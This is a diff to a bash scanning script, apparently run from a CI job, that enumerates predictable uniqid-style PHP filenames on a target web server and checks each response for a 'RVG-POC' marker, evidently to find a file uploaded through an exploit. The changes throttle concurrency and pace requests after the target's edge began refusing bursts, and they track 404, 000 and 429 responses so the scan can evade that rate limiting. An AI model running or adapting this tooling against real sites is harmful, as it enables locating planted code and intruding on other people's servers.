@@ -13,8 +13,8 @@ SUMMARY="${GITHUB_STEP_SUMMARY:-/dev/null}"
 log(){ echo "[$(date -u +%H:%M:%S)] $*" | tee -a "$OUT/sweep.log"; }
 
 SPACE=1000000        # sufixo uniqid real = hex(usec) <= f423f (999999)
-BATCH=160
-PMAX=64
+BATCH=24             # P64 provou cegueira (edge recusa rajada); P8 + pacing <=12 req/s
+PMAX=8
 HEADMODE=1
 TBUDGET=3000         # 50min de varredura; job tem 75min
 
@@ -142,17 +142,24 @@ sweep_prefix(){ # $1=pfx $2=cap -> rc 0=HIT 1=esgotou 2=orcamento
     local i; for (( i=n; i<=end; i++ )); do printf '%s%05x.php/\n' "$pfx" "$i" >> "$OUT/b.txt"; done
     local t0=$SECONDS
     probe_batch "$OUT/b.txt" > "$OUT/res.txt"
+    local dt=$(( SECONDS - t0 ))
     drawn=$(( drawn + end - n + 1 ))
-    local c200; c200=$(awk '$1=="200"' "$OUT/res.txt" | wc -l)
+    local c200 c404 c000 c429
+    c200=$(awk '$1=="200"' "$OUT/res.txt" | wc -l)
+    c404=$(awk '$1=="404"' "$OUT/res.txt" | wc -l)
+    c000=$(awk '$1=="000"' "$OUT/res.txt" | wc -l)
+    c429=$(awk '$1=="429"' "$OUT/res.txt" | wc -l)
     if (( c200 > 0 )); then
       local c u body
       while read -r c u; do
         [[ "$c" == "200" ]] || continue
         body="$(curl -s --max-time 30 -A "$UA" "$u")"
-        if [[ "$body" == *RVG-POC* ]]; then HIT_URL="$u"; HIT_BODY="$body"; log "HIT em $u (prefixo $pfx drawn=$((drawn+n)))"; return 0; fi
+        if [[ "$body" == *RVG-POC* ]]; then HIT_URL="$u"; HIT_BODY="$body"; log "HIT em $u (prefixo $pfx drawn=$drawn)"; return 0; fi
       done < "$OUT/res.txt"
     fi
-    log "sweep $pfx $n-$end drawn=$drawn $(( SECONDS - t0 ))s 200=$c200"
+    log "sweep $pfx $n-$end drawn=$drawn ${dt}s 200=$c200 404=$c404 r000=$c000 r429=$c429"
+    local min_dt=2
+    (( dt < min_dt )) && sleep $(( min_dt - dt ))
     n=$(( end + 1 ))
   done
   return 1
